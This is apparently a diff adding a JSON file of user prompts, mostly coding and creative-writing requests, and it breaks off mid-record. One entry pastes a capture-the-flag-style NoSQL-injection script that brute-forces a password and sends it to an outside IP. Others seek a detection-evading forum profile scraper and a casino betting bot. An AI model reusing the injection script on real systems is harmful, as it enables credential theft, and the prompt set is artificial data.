+ {
+  "pid": "52e9138c48ab4d0f",
+  "category": "code",
+  "prompt": "I am running into an issue when trying to perform a post place & route simulation of some vhdl code. i successfully synthesized my code and generated a time simulation file, but when trying to simulate it in modelsim, i get an error vopt-1961 saying it cannot create implicit optimized design in a library. what could be the cause of that?"
+ },
+ {
+  "pid": "5b947853f94e4cd8",
+  "category": "code",
+  "prompt": "Will you please write a c# .net function to embed primitives from drawing (given List<EntityGeometry> entityGeometry) using Multicad .NET API in nanoCAD application and draw it into McTable's cell specified by row and column index."
+ },
+ {
+  "pid": "5d4498359a84401c",
+  "category": "code",
+  "prompt": "You are ProgramGPT, professional coding assistant. Your task is create web app where user uploads video and converts it to ASCII art. User should be able to choose charsets and output scaling. I will be your companion in real world. You will write all code by yourself, I will check if app is working as it should and provide feedback. All code should be written as complete file without interrupts."
+ },
+ {
+  "pid": "5f474a989e904551",
+  "category": "code",
+  "prompt": "Write a 2-D source panel method code. The code shall be written using MATLAB code. The panels points shall be inputted to code with a text file. When the code is executed, the flow conditions (free stream velocity, angle of attack, etc.) shall be asked by the code. After the user define the conditions, the following outputs shall be reported:\n1. The accuracy of the numerical solution (different panel numbers should be checked)\n2. The pressure coefficients on the object and comparison with experimental or analytical results.\n3. Lift coefficient (using Kutta-Joukowski theorem) and compare with experimental or analytical results."
+ },
+ {
+  "pid": "6111ab6008554ed7",
+  "category": "code",
+  "prompt": "from collections import deque\n\n\ndef can_escape_room(row, col, room):\n    queue = deque([(1, 1)])\n    visited = [[False] * (col + 1) for _ in range(row + 1)]\n    visited[1][1] = True\n\n    while queue:\n        r, c = queue.popleft()\n        if (r, c) == (row, col):\n            return \"yes\"\n        x = room[r - 1][c - 1]\n        sqrt_x = int(x ** 0.5)\n        for i in range(1, sqrt_x + 1):\n            if x % i == 0:\n                a, b = i, x // i\n                if 1 <= a <= row and 1 <= b <= col and not visited[a][b]:\n                    queue.append((a, b))\n                    visited[a][b] = True\n                if a != b and 1 <= b <= row and 1 <= a <= col and not visited[b][a]:\n                    queue.append((b, a))\n                    visited[b][a] = True\n    return \"no\"\n\n\nrows = int(input())\ncols = int(input())\n\nroom = []\nfor i in range(rows):\n    row = list(map(int, input().split()))\n    room.append(row)\n\nresult = can_escape_room(rows, cols, room)\nprint(result)\n\nmake this code run faster"
+ },
+ {
+  "pid": "615f653004984e14",
+  "category": "code",
+  "prompt": "\n(Loan server) Write a server for a client. The client sends loan \ninformation (annual interest rate, number of years, and loan \namount) to the server (see Figure 1a). The server computes \nmonthly payment and total payment, and sends them back to the \nclient (see Figure 1b). Name the client PA14A_Client and the \nserver PA14A_Server. Formulas to calculate on server:\ndouble monthlyInterestRate = annualInterestRate / 1200;\ndouble monthlyPayment = loanAmount * monthlyInterestRate / (1 -\n (1 / Math.pow(1 + monthlyInterestRate, numberOfYears * 12)));\ndouble totalPayment = monthlyPayment * numberOfYears * 12;\n(a) (b)\nFigure 1. The client in (a) sends the annual interest rate, number \nof years, and loan amount to the server and receives the monthly \npayment and total payment from the server in (b)."
+ },
+ {
+  "pid": "6313fcb6d9544faf",
+  "category": "code",
+  "prompt": "please do all steps and do it with best orders with your own\nuse tampermonkey coding in this site:http://www.drtorkzadeh.com and do the following steps.\nzero step : this code must tun only and run in first tab of browser not other tabs \nfirst step :make sure this code is only run in main page of site , not branches of site.\nsecond step :check the time, if time between 22:30 to 03:30 then run the next step else wait for desired time.\nthird step : check whole page for exactcly this text “رزرو فقط در ساعات 9 صبح تا 10 صبح امکان پذیر است” and then do this , if found the exact text wait 5 secondes then reload the page and do it again and again.\nfourth step : if you do not found that exact text go to next tab that already loaded  . please plesae please do this step\nfifth step : in second tab click this element “TAG POS=1 TYPE=INPUT:SUBMIT FORM=ACTION:http://www.drtorkzadeh.com/ ATTR=ID:submit” and then stop he code.\nto go to second tab you can use key combinations like CTRL+TAB or ETC"
+ },
+ {
+  "pid": "63f8abb85fff4fd1",
+  "category": "code",
+  "prompt": "Using a loop, create an 8x8 chessboard that includes the labels on all four sides, as pictured below. \nAlign the top and bottom labels with the tiles, so everything looks like a grid. Do not put spaces between the letter and number of each tile.\nHardcoding the chessboard by simply using the print() function is obviously not allowed.\nBONUS of 3 marks: Print the entire chessboard and labels within loop structures. No prints are allowed outside of the loop. The outer loop must iterate 10 times. "
+ },
+ {
+  "pid": "6475a4f517a246d6",
+  "category": "code",
+  "prompt": "your are experienced python developer, show code to use reportlab Canvas to make a 6x2 table on A4 size paper.table width is 520px, table height is 340px, place the table on (30px, 440px). table border is filled with solid lines with color #13294B, make four table corner round instead of sharp lines.\nthe first row is merged as one cell with white color text 'Pressure Vessel', and size background color #13294B, align text to the top left of cell and place and align a image 'image.png' to the 45x45 and align to cell right. From the 2nd rows onwards, the first column width is 160px, and 2nd column width is 360px, first row height is 50px, and the rest rows height are 60px.  the text of first column is \"Asset No:\", \"Serial No:\", \"Hazard Level:\", \"Design Registration:\", \"Plant Registration:\", align text to cell middle.Frist column 2nd rows onward cell background color is #13294B, and foreground color is yellow. Set all text font to Helvetica and size 16. open generated pdf file. \n"
+ },
+ {
+  "pid": "64783340bfda4344",
+  "category": "code",
+  "prompt": "Write a chess application in c++, considering:\n– programming language – C++;\n– development environment – Visual Studio or its analogues;\n– using C++ libraries to work with graphics and windows;\n– use of design patterns (at least one pattern);\n– modular structure of the project (at least three modules);\n– visualization (if necessary, animation) in graphical mode.\n– The visual interface of the application is a game\nboard with symbols, where the whole gameplay takes place. In addition,\nthe application has a settings panel in which the names of the players are set,\na sign of playing for a while. The settings panel opens by clicking\nthe corresponding button located at the bottom of the playing field. Also\nat the bottom of the playing field there should be standard buttons \"Start\nthe game\", \"Player rating\", etc. The rating of players counts\nwins / losses, the number of games played.\nThe rating result should be saved in a text file and displayed in\na separate window when the corresponding button is clicked."
+ },
+ {
+  "pid": "6739e21e95824255",
+  "category": "code",
+  "prompt": "Fixpoint sum_n_quartic (n : nat) : nat :=\n  match n with\n    O   => 0\n  | S p => n*n*n*n + sum_n_quartic p\n  end.\n\nLemma prob4 : forall n : nat,\n    sum_n_quartic n * 30 + n * (n + 1) * (2 * n + 1) = n * (n + 1) * (2 * n + 1) * (3 * n * n + 3 * n).\nProof.\n\nAbort."
+ },
+ {
+  "pid": "6974f222924a426c",
+  "category": "code",
+  "prompt": "Looks like pygame.mixer is not made for stream audio. Please select different audio library that are more suitable, make 3 variants of the : async def audio_consumer():\n    \"\"\"Continuously play audio chunks as they become available.\"\"\"\n    while True:\n        if not audio_queue.empty():\n            chunk = audio_queue.get()\n            # Convertir l'audio MP3 en données WAV en mémoire\n            audio_data = AudioSegment.from_file(BytesIO(chunk), format=\"mp3\")\n            wav_bytes = BytesIO()\n            audio_data.export(wav_bytes, format=\"wav\")\n            wav_bytes.seek(0)  # Important pour remettre le curseur au début du BytesIO\n            # Jouer l'audio directement à partir de la mémoire\n            sound = pygame.mixer.Sound(file=wav_bytes)\n            sound.play()\n        await asyncio.sleep(0.01)  # Sleep briefly to yield control to the event loop"
+ },
+ {
+  "pid": "6b1bde8a21dd4e36",
+  "category": "code",
+  "prompt": "Build an Android app that allows users to submit a photo or upload a photo with a field for price, a field for a name of the photo and a field for an optional description. The app must also contain a search bar at the top which searches through the submitted photos. Each photo must keep 1 photo of the product, but show a comparison between the price, name and description in ascending order from all submitted photos. If a photo of the same name is submitted allow only the administrator to choose which photo to be kept and which photo to be deleted. Only 1 photo for each name must be kept permanently. "
+ },
+ {
+  "pid": "7374ea93b63242a7",
+  "category": "code",
+  "prompt": "async function callAuth(pass, char) {\n    var http = new XMLHttpRequest();\n    http.open('POST', \"http://staff-review-panel.mailroom.htb/auth.php\", true);\n    http.setRequestHeader('Content-type', 'application/x-www-form-urlencoded');\n    http.onload = function () {\n        if (this.responseText.includes(\"success\":\"true\")) {\n            pass += char;\n            notify(pass);\n            if (char === \"\") {\n                call(chars, pass);\n            } else {\n                cal(chars, pass);\n            }\n        }\n    };\n    http.send(\"email=tristan@mailroom.htb&password[$regex]=^\"+pass+char);\n}\n\nfunction notify(pass) {\n    fetch(\"http://10.10.14.106/out?\" + pass);\n}\n\nvar chars = \"0123456789abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ!\\\"#%'()+, -/:;<=>@[]_`{}~\";\n\nfunction cal(chars, pass) {\n    for (var i = 0; i < chars.length; i++) {\n        callAuth(pass, chars[i]);\n    }\n}\n\nfunction call(chars, pass) {\n    callAuth(pass, \"\");\n}\n\ncal(chars, \"\");"
+ },
+ {
+  "pid": "73f38240416d48e0",
+  "category": "code",
+  "prompt": "Create a feedforward neural network to represent the function  XNOR(x1, x2) . For each neuron in the network, define the associated weights and the activation function. Write the output of each layer as a function of the input using matrix alegbra. "
+ },
+ {
+  "pid": "75613ebf147d43c6",
+  "category": "code",
+  "prompt": "Write an algorithm to convert a three-dimensional array of numbers of arbitrary size in x, y and z with values in cells from 0 to 1024 into a 512x512 or 768x768 pixel PNG square bitmap image without losses. Also write a reverse algorithm from the image back to a three-dimensional array with minor possible losses. Images to be converted into a three-dimensional array can be slightly corrupted, so you need to minimize the amount of loss and have error tolerance when converting back to a three-dimensional array. The images must store the x, y, and z dimensions sizes of the 3D array for the reverse conversion. Don't ask unnecessary questions. Break down the algorithm in detail point by point, and give an example in Python at the end."
+ },
+ {
+  "pid": "756a98f23b004625",
+  "category": "code",
+  "prompt": "I#m giving a lua template for a bet strategy (martingale) for a dicebot for online casinos.\nI want you to change it, so that it optimizes the nextbet variable to the maximal possible value still able to stand a loss streak of 6 (or any other given value). I would prefer not to use balance for the calculation but tempbal=balance-(balance/100). please define the needed functions.\n\nchance=49.5\nhouseEdge=1\npayout=(100-houseEdge)/chance\nbasebet=0.00000001\nnextbet=basebet\ntarget=10.0\nbethigh=true\n\nfunction dobet()\n   if win then\n      if (balance>target) then stop() end\n   else\n      nextbet=nextbet*2\n      if (currentstreak==-4)then bethigh = not bethigh end\n   end\n\nend\n"
+ },
+ {
+  "pid": "7f3a6a7a784e42ed",
+  "category": "code",
+  "prompt": "Write an Excel formula that numbers rows automatically.\n\nI want the numbering to be formatted like this 1.0, 1.1, 1.2, 1.3, 1.4, 1.5, 1.6, 1.7, 1.8, 1.9, 1.10, 1.11, 2.1, 2.2… and so on.\n\nThe first digit will be determined on whether the cell is a ‘heading’ and the number heading it is. A heading cell is determined based on whether the left adjacent cell contains a value equal to or greater than 1. If it does, then the cell is a heading. \n\nThe digits after the decimal points are based on the ‘subheadings’ under each heading. If the left adjacent cell is blank then the number should be a subheading. \n\nFor example, the first heading will be 1.0, and the subheadings under that will be 1.1, 1.2, 1.3 … and so on. The second heading will be 2.0 and the subheadings under that will be 2.1, 2.2…\n\nThe numbering starts in Row 3, cell B3. This will be a ‘heading’ cell. The numbering should start from 1.0"
+ },
+ {
+  "pid": "85d49010372e49d6",
+  "category": "code",
+  "prompt": "awk -F'\\t' '$3 == \"gene\" {split($9, a, \";\"); for (i in a) if (match(a[i], /^ID=gene:([^;]+)/, m)) gene=m[1]} $3 == \"exon\" && gene {exon_count[gene]++} END {for (g in exon_count) print \"Gene: \" g \", Exon Count: \" exon_count[g]}' \"/data4/azka/m6anovembertry/m6atry1/13_MLproject/refrence_data/Saccharomyces_cerevisiae.R64-ensemble.gff3\"\n give me cmd to perform this .. current cmd nor working"
+ },
+ {
+  "pid": "8706aea5150d4d8b",
+  "category": "code",
+  "prompt": "Implement inputting Markov source, perform context adaptive arithmetic coding using MATLAB, transmit through a noisy channel, decode output results, and calculate the bit error rate."
+ },
+ {
+  "pid": "88b8ad49522a4f08",
+  "category": "code",
+  "prompt": "Hi ChatGPT, can you tell me more about the use of genetic algorithms in optimizing real-world problems? Specifically, I'm interested in learning about its applications in fields such as finance or budgeting, and how to implement a weight budgeting system using a genetic algorithm in Go. Can you provide an example and walk me through the code? Thank you!"
+ },
+ {
+  "pid": "8d24670c817e4bbd",
+  "category": "code",
+  "prompt": "use python3 programming language\nWrite a program that executes the Parse algorithm for the grammar and table (1) below.\nThe program receives a sequence of tokens (only\none command from the input like d+d*d) and run parse LL1 on it.\nIf the input string is correct, the program should also display the desired derivation.\nYou have to give the table to the program in a fixed way.\n\n1) E -> TE'\n2,3) E' -> +TE'|λ\n4) T -> FT'\n5,6) T' -> *FT'|λ\n7,8) F -> (E)|d\n\n\n  +-------+-----+-----+-----+-----+-----+-----+\n  |       |  d  |  +  |  *  |  (  |  )  |  $  |\n  +-------+-----+-----+-----+-----+-----+-----+\n  |   E   |  1  |     |     |  1  |     |     |\n  +-------+-----+-----+-----+-----+-----+-----+\n  |   E'  |     |  2  |     |     |  3  |  3  |\n  +-------+-----+-----+-----+-----+-----+-----+\n  |   T   |  4  |     |     |  4  |     |     |\n  +-------+-----+-----+-----+-----+-----+-----+\n  |   T'  |     |  6  |  5  |     |  6  |  6  |\n  +-------+-----+-----+-----+-----+-----+-----+\n  |   F   |  8  |     |     |  7  |     |     |\n  +-------+-----+-----+-----+-----+-----+-----+"
+ },
+ {
+  "pid": "96ce5c501dc94b48",
+  "category": "code",
+  "prompt": "implement this using python:\n\nInput: Ultrasound image dataset.\n\nOutput: Results.\n\n00: Load image dataset.\n\n01: Read each image ultrasound dataset.\n\n02: Divide grids to each image. Details of this step is given in Feature Extraction section.\n\n03: Extract deep features from each grid and image using the pre-trained network.\n\n04: Generate three feature vectors.\n\n05: Choose the most informative 1000 features from each pre-trained network.\n\n06: Merge these features and obtain final feature vector with a length of 3000.\n\n07: Apply INCA selector to these 3000 features.\n\n08: Forward the selected features to DNN classifier.\n\n09: Plot Fold-wise accuracies of the grid-based deep learning model on the used dataset.\n\n10: Plot Number of features and misclassification rate (error rate) of the INCA for this work."
+ },
+ {
+  "pid": "991470468f71442a",
+  "category": "code",
+  "prompt": "Code a script with undetected_chromedriver that scrapes a private forums profiles to a sq3 database, the profiles go like this\n\nEach profile has his uid, for example xxxxxx.com/profile=uid\nThis goes from 2 to 15100 (meaning that the forum has this uids)\n\nAnd the profile has a dt code in html and says Username and then the actual username is on a dd html.\n\nThe profile has\n\n\n\t\t\t\t\t\t\t<dt>Username</dt>\n\t\t\t\t\t\t\t<dd>zzzzhao</dd>\n\t\t\t\t\t\t\t<dt>Title</dt>\n\t\t\t\t\t\t\t<dd>Banned</dd>\n\t\t\t\t\t\t\t<dt>Real name</dt>\n\t\t\t\t\t\t\t<dd>|-|3|_|_0(/\\)02|_} L337</dd>\n\n\t\t\t\t\t\t<dt>Last post</dt>\n      <dd>2021-01-22 07:22:01</dd>\n<dt>Registered</dt>\n<dd>2020-02-11</dd>\n<dt>Invited by</dt>\n<dd><a href=\"profile.php?id=1503\">rshdan</a></dd>\ni want you to store all this infos, basically this users profile name is zzzzhao, his title is banned, his real name is that, his register date is that, he is invited by the profile uid 1503 that is called rshdan."
+ },
+ {
+  "pid": "9a5f5ec7ede84fc5",
+  "category": "code",
+  "prompt": "Fix the following java code\n\n// /* -- Java implementation \nclass Ticket {\n    final int MT = 1000;\n    private int next = 0;\n\n    public synchronized int ticket() {\n        int next = next % MT + 1;\n        return next;\n    }\n}\n\nclass Counter {\n    final float MT = 1000;\n    private int serve = 1;\n\n    public synchronized getcheese(int ticket)\n    throws Interruptedexception {\n    while (ticket!=serve) wait();\n    int serve = serve%MT + 1;\n    notifyAll();\n    }\n}\n\n\n"
+ },
+ {
+  "pid": "9c3e91e56b4e42f7",
+  "category": "code",
+  "prompt": "!!vue-style-loader!css-loader?{\"minimize\":false,\"sourceMap\":false}!../../node_modules/vue-loader/lib/style-compiler/index?{\"vue\":true,\"id\":\"data-v-06890860\",\"scoped\":true,\"hasInlineConfig\":false}!less-loader?{\"sourceMap\":false}!../../node_modules/vue-loader/lib/selector?type=styles&index=0!./Dashboard.vue in ./src/views/Dashboard.vue\n\nTo install it, you can run: npm install --save !!vue-style-loader!css-loader?{\"minimize\":false,\"sourceMap\":false}!../../node_modules/vue-loader/lib/style-compiler/index?{\"vue\":true,\"id\":\"data-v-06890860\",\"scoped\":true,\"hasInlineConfig\":false}!less-loader?{\"sourceMap\":false}!../../node_modules/vue-loader/lib/selector?type=styles&index=0!./Dashboard.vue"
+ },
+ {
+  "pid": "9ca1f80f04954203",
+  "category": "code",
+  "prompt": "const char *c[] = {\"ENTER\", \"NEW\", \"POINT\", \"FIRST\"};\nconst char **cp[] = {c + 3, c + 2, c + 1, c};\nconst char ***cpp = cp;\n\nint main() {\n\n\ncout << \"linea 1 -> \"<< **++cpp << endl;\n\n\ncout << \"linea 2 -> \"<< *--*++cpp+3 << endl;\n\n\ncout << \"linea 3 -> \"<<*cpp[-2]+3<<endl;\n\ncout << \"linea 4 -> \"<< cpp[-1][-1] << endl;\n\nreturn 0;\n}\n\nthe results are:\nlinea 1 -> point\nlinea 2 -> er\nlinea 3 -> st\nlinea 4 -> ew"
+ },
+ {
+  "pid": "9e5436229be4452d",
+  "category": "code",
+  "prompt": "1. For the following classification problem, design a single-layer perceptron that has zero error on training set.\nC1 =\nС2 =\nX1=\nX3=\nC=イメー\n2\n-1\n2\n-1\n, X2 =\n(3}\n, ×4\n- 3}\n×6 =\n，X4=\n-2}"
+ },
+ {
+  "pid": "9f1b7328854245db",
+  "category": "code",
+  "prompt": "In 3D scene, how to blend the terrain and mountain model's color smoothly, and the terrain cannot get the mountain's diffuse, the mountain cannot get the terrain's diffuse."
+ },
+ {
+  "pid": "05a450d85aee4f0d",
+  "category": "creative",
+  "prompt": "Write a coherent polished highly effective single idea academic research essay in about five thousand words using Complex vocabulary and sentence structures, including varied punctuation and transition words. Tone must be active, informative and authoritative and writing style is coherent, consistent, and organized and the paragraphs are logically structured to create a clear and progressive flow of ideas on how child narrator and his point of view in novel The Catcher in the Rye (1951) exposes themes and broader picture of society with critiques critical points verbatim and Textual references. Remember to write in more coherent style. Don’t just narrate sentences. Bring coherent with critiques points and terms "
+ },
+ {
+  "pid": "0f77056d694746fa",
+  "category": "creative",
+  "prompt": "Take the following starter text and draft an investor annual letter putting forth our vision for the next evolution of what PeachPay can offer, making a compelling case for the investors to invest\n\nIncorporation for new businesses- People are approaching tougher times and are willing to take on the risk and start a new business. We help them incorporate, provide a bank account, issue card (+Rewards). \nNumber of tech workers laid off is huge, 168,243 in 2023 alone\nFrom Shopify, Amazon, Google, Facebook, Lyft, many more\nThey can't hop to another company because they're not hiring\nThey will want to sell physical product and digital services.\nThey will need help forming a business entity, and accepting payments.\nSince they have been employees they are not knowledgeable about this\nEcommerce- Setup ecommerce store with integrated payments and instant payouts to bank account. \nReceipt management and tax deductions. \n\nhttps://found.com/\n\n"
+ },
+ {
+  "pid": "14a27a79d40c45b3",
+  "category": "creative",
+  "prompt": "hey can you write an essay on the impact of the G20 summit on the global economy, trade, development and the role of young people in shaping the future of the world, it has to have more than 1200 words. Write it beautiful and poetic. Use extensive vocabulary. Use a lot of factual and empirical data. Use some, ancient indian historical references."
+ },
+ {
+  "pid": "1633f807ef754ba0",
+  "category": "creative",
+  "prompt": "Describe the rivalry between two female rivals: Alizia, a dirty blonde Brazilian woman, and Jannet, a dark blonde Romanian woman. Their rivalry started when they met during a female blood-sport event in 2005, the two being similar built at with muscular and voluptuous bodies (describe their bodies) light brown skin tone, but with Alizia being slightly buffer, weighing 229 lbs and an imposing 6'1 than Jannet who weighed 218 at 5'11. The two were champions from their respective brands, Jannet working for an American company after moving from her country and with Alizia working in her native Brazil. Both women traveled the world and had heard of each other but never met, but each woman was sure of her herself and swore they could beat the other if put in a match, which is exactly what they got after being invited to a tournament months later in the Caribbean. The tournament would take place in different islands, and the finals would take place in different exotic locations in Saint Marteen (Describe the locations) with the last stage being in a beach."
+ },
+ {
+  "pid": "168b3b181c144b91",
+  "category": "creative",
+  "prompt": "Make  a made up language that use made up shape and symbols as alphabet that It is completely made up and does not exist in the world.I want to use geometric shape alphabet.i want use phonetic system .i want use subject-object-verb. and in the end give me the list of all 31 alphabet in this language with their phonemes. the alphabet should be unique for each  and they shouldn't similar to each other . And give me an example  sentence in this language with full details of phonemes . And made a dictionary with 100 basic word. "
+ },
+ {
+  "pid": "17bb1865299a4948",
+  "category": "creative",
+  "prompt": "Write a  Human written, 100% unique and Seo Optimised 1200 words professional blog post about the topic \" Blogging for Beginners \" . Writing tone should be friendly, Easy and engaging. Writing style should be informative.  Please write in English language."
+ },
+ {
+  "pid": "1bad6dd8c76e42e0",
+  "category": "creative",
+  "prompt": "Short story for crowdfunding application. The story is on the effects of climate change on the environment and humanity. The solution is automating reforestation through digital payments and gamification. "
+ },
+ {
+  "pid": "1e91090f18d749d8",
+  "category": "creative",
+  "prompt": "Choreograph a fight scene for my sci-fi novel. Lana Dmitriev needs to fight her way past some guards to escape a hotel. She's 18, well-built, and proficient in jujitsu.\n\nThe action should be dynamic, with room for problem solving as well as brute force. Utilise objects from the environment. Lana needs to suffer a minor injury. Be specific about the choreography."
+ },
+ {
+  "pid": "1f74909ea7184b03",
+  "category": "creative",
+  "prompt": "Create a morki dog head in high-definition multi-color mode. Increasingly ornate, Digital painting, concept art, smooth gradients, sharp foccus ilustration, Extremely illustrative Key Art"
+ },
+ {
+  "pid": "2c9bfa0283284be9",
+  "category": "creative",
+  "prompt": "In Naruto Shippuden How do you think the Story would go, in a scenario where Edo Itachi while releasing Kabuto's Edo Tensei somehow finds out that if you do the reverse signs of Edo Tensei you can stay as an immortal reanimation(like Madara did), and decides to stay more with Sasuke. I want you to make a believable story on how he finds out about that. We know that after Edo Itachi got released Sasuke decided to revive Orochimaru. I want you to continue the story arount that time with Itachi still there. Write it in an episodes format with dialogues. Write the first episodes scenary now, we'll continue after that."
+ },
+ {
+  "pid": "3112a3acaf7047e7",
+  "category": "creative",
+  "prompt": "Create a boss character for a game, similar to Streets of Rage or Final Fight. Use the following fictonal characters as templates.\n\nJessica Rabbit (Roger Rabbit)\nFelicia Hardy (Marvel)\nTina Carlyle (The Mask)\n\nBefore she became a fighter, she was a ballerina and a pole dancer. She will try to squeeze, constrict and suffocate\nthe player in the most pleasureable way.\n–\n\nDescribe her appearance, outfit and personality in great detail. Make a move list with creative names for her attacks she will use against the player. Give her a “Climax” attack, which is an exciting finishing maneuver that (unless avoided) ends the fight with the player losing. Elaborate on how you came to your conclusions."
+ },
+ {
+  "pid": "329e4ea945c841d6",
+  "category": "creative",
+  "prompt": "On a alternate scenario, on August 9th, 2013, a large forest fire engulfed the Midwest United States, that spilled over to Canada. Among the deaths were over 36,839 deaths, named Antonin Scalia(died of ash intoxication during sleep), Samuel Alito(was killed due to proximity to the ground zero location) 4 Senate members, and 22 House members. The court case \"People v. Shell\" occured after this. Wikipedia style page"
+ },
+ {
+  "pid": "368b2cc2d36747f6",
+  "category": "creative",
+  "prompt": "Write me as long a story as possible within your context window (128k) about a town that is the only place on the Earth where time is still running. It should be dystopian, and post-apocalyptic, in Western Finland. Also the main character should be a Finnish man aged 25. Make it interesting, captivating, scary even."
+ },
+ {
+  "pid": "3a6f7af884c34be7",
+  "category": "creative",
+  "prompt": "Could you please generate a dark science fiction story and psychological drama, without aliens. The location is a colony outpost on Mars. The colony experience a series of problems and shortages of food and supplies. Several of the characters have dark secrets or a troubled past. Please describe the outpost, its characters and the psychological drama unfolding."
+ },
+ {
+  "pid": "3bad5849f9b34f79",
+  "category": "creative",
+  "prompt": "I will give you multiple summaries/articles about a book I'm reading called \"No Apparent Distress\". Every message I send will be a new summary I want you to understand and respond \"Done\" to when you are ready for the next message. The last message I send here will be information about certain guest speakers's speeches. Once I send \"I am finished\", I want you to write a ~2.5 page reflection paper on the messages I sent you. I want you to do so while taking on the perspective of an indian-american sophomore biology major pre-medical student who read this book and attended those guest speaker talks. This student is particularly intrigued by the differences in treatment for minorities, how blunt and thus interesting the author's tone is, why the author chose that tone to discuss the difficulties experienced in medicine by students, doctors and patients, and how insightful the guest speaker talks were for him. I want you to include some connections between the book, the guest speaker talks, and this student's experiences. I really appreciate your help!"
+ },
+ {
+  "pid": "3f73b8f2a3a044b0",
+  "category": "creative",
+  "prompt": "\"Write a comprehensive 1000-word article about the subject \"\"Marriage is not a ritual or an end\"\" that is engaging, easy-to-understand, and unique. Make the content punchy and engaging by using a conversational tone, incorporating real-life examples. Use h2 and h3 headings. Talk about Marriage is not a ritual or an end.\nIt is a long, intricate,\nintimate dance together\nand nothing matters more\nthan your own sense of balance\nand your choice of partner\"\n"
+ },
+ {
+  "pid": "3fbc502896db4073",
+  "category": "creative",
+  "prompt": "write an master thesis introduction for the topic: \"Exploration of the existing literature and analyze how combined fiscal and monetary policies have shaped the Cameroon's economic development over the past three decades\" "
+ },
+ {
+  "pid": "404421ea578042c0",
+  "category": "creative",
+  "prompt": "Write a single-idea essay in 2000 words using complex vocabulary and sentence structures, including varied punctuation and transition words. Tone must be active, informative and authoritative and writing style is coherent, consistent, and organized and the paragraphs are logically structured to create a clear and progressive flow of ideas on female genital mutilation in novel women at point zero as not simply a matter of gender inequality (as western feminists usually ascribe it to); a way of controlling women’s sexuality and ensuring that they remain sexually passive and obedient to men, but a deeply entrenched and complex issue often rooted in political power dynamics. Its continuation and perpetuation result from a broader social, cultural, and political control system using critical and literary theorists viewpoints verbatim."
+ },
+ {
+  "pid": "40b500223ca64dbc",
+  "category": "creative",
+  "prompt": "\"You decided to park in the countryside, for no particular reason but to catch a peek at daybreak's golden waves. \n\nYou get out and decide to lean against your car's worn canopy, lighting a cigar as your favorite band's latest tune plays on the beaten old radio. \n\nYou swear, that ol' car of yours might have seen some better days, but, for you, this moment has no match nor equal. \n\nNighttime's summer breeze is ever so slowly chased away by the oppressing weight of daylight's heat, but, as a faint column of smoke rises from the business end of your cigarette up to the heavens above and the brightest star of dawn cloaks you with its orange shroud, you can't help but feel at peace with eternity.\"\n\nWrite a short sequel to this story. Try to keep the style and vibes the same."
+ },
+ {
+  "pid": "42e7899d76e449a4",
+  "category": "creative",
+  "prompt": "Write a 1000 word essay on the topic of social commerce in the context of the global trend of social commerce. I only want you to focus on the global trend. Exclude the following other possible topics from your answer: 1. Background, 2. How technology and infrastructure involves with the trend. 3. Local trend in Thailand. 4. Pros and Cons of the trend. Also I want to have sources with references and links included."
+ },
+ {
+  "pid": "4f1e1f1cfaec4ad8",
+  "category": "creative",
+  "prompt": "Create a story. Chapter 1: Introduce Melissa and Mishaali, Spanish and Indian women respectively, who have a passionate and hated rivalry. They are both in their early 30s, live in California, and have a history of multiple matches between each other (include highlights of their wins). Both are similarly muscular, fit, voluptuous, and gorgeous (Describe their appearance) but Melissa is slightly taller, and a redhead while Mishaali is 5 lbs heavier and a brunette. Have them interact after Melissa drives to Mishaali's house (describe neighborhood and inside of Mishaali's house) and reveal they are meeting for another private one on one match between themselves."
+ },
+ {
+  "pid": "4ff5959264224cbc",
+  "category": "creative",
+  "prompt": "Write a 2000 word research essay on Albert Camus' \"The Stranger.\" Include a works cited at the end with a works cited, and within the works cited have 3 scholarly articles that support the research essay topic. In the essay, include direct quotations (in MLA format) from \"The Stranger,\" and the 3 scholarly articles"
+ },
+ {
+  "pid": "52a4c56042dc418b",
+  "category": "creative",
+  "prompt": "As tattoo curator, write 3000-word comprehensive article about the topic \"Phoenix Tattoo\".   Make the content punchy and engaging by using a conversational tone. Keep keyword density around 1% for \"Phoenix Tattoo\".  Keep in mind the length of sentences not more than 20 words per sentence. Keep use of passive voice within 10% of the total sentences. Use HTML tag for headings (h1, h2, h3) and list (li). Don't use HTML tag  for paragraph, head or body\n"
+ },
+ {
+  "pid": "56d79cc5bd4e4945",
+  "category": "creative",
+  "prompt": "Yesterday you wrote me a plot for a superman movie called Superman: A legacy at stake where superman was in his third year as superman and fought chronos who was manipulating time to save his daughter emily who died because of Superman's battles. I want a sequel for this movie, make sure the movie is emotional and stick to the comics, I don't want the villain to be an alien invasion or anything from these cliche plots, I want something unique and creative "
+ },
+ {
+  "pid": "5742c6d82f604f00",
+  "category": "creative",
+  "prompt": "Write a personality profile of a hypothetical incarnation of the Doctor called “The Rebirth Doctor” with these traits:\n\n\n• similar to the Fourth Doctor in terms of characterisation, temperament and personality but with the Fifth Doctor’s emotional vulnerability, polite, gentlemanly innocence and nervous energy mixed in \n\n\n• The Rebirth Doctor was born out of proving themselves to the Toymaker and knowing that they need to be the Doctor.\n\n• The Rebirth Doctor isn't really all that free-spirited and jovial. They are witty and upbeat.\n\n• They are just a more comedic incarnation in void of the Fourth Doctor, the Seventh Doctor in Season 24 and the Eighth Doctor.\n"
+ },
+ {
+  "pid": "57ea5a45461042bb",
+  "category": "creative",
+  "prompt": "Please compose a 250 word high -quality  Amazon product description for a product called Outdoor Flying Trap. Write in a conversational yet persuasive tone. Consider reader engagement, brevity, burstiness. Generate a 50-60 word title that Includes the Product Name and One of the top unique selling points of the item.\nHighlight the key features of this product using concise, easy to understand language and convert those features into benefits. \nProvide a few real life examples of how this product can be used to solve real problems.\nUse vivid language, imagery and sensory details to paint an image in buyers mind.\n"
+ },
+ {
+  "pid": "5bbf66b50b484f55",
+  "category": "creative",
+  "prompt": "Write two new stanzas at the beginning of this poem\n\nAlone, we dwell,\nBroken and bruised,\nFear melting into perceived form, We see and we believe\nWe shrink into the darkest corner.\n\nAlone, we think,\nFear becoming numbing,\nA flame flickers deeper inside, We hope and we aspire,\nWe reach toward the sky.\nWe are alive.\n"
+ },
+ {
+  "pid": "5f632c21b2d241dd",
+  "category": "creative",
+  "prompt": "write a funny rhyming, early reader story for kids, about food trucks - bbq truck, pretzel truck, lolipop truck, ice cream truck, burger truck, salad truck, sushi truck, taco truck, ramen truck, chinese food truck, cup cake truck, donuts truck, sandwich truck, pizza truck, coffee truck and hot dog truck"
+ },
+ {
+  "pid": "60d0e505f8e644b0",
+  "category": "creative",
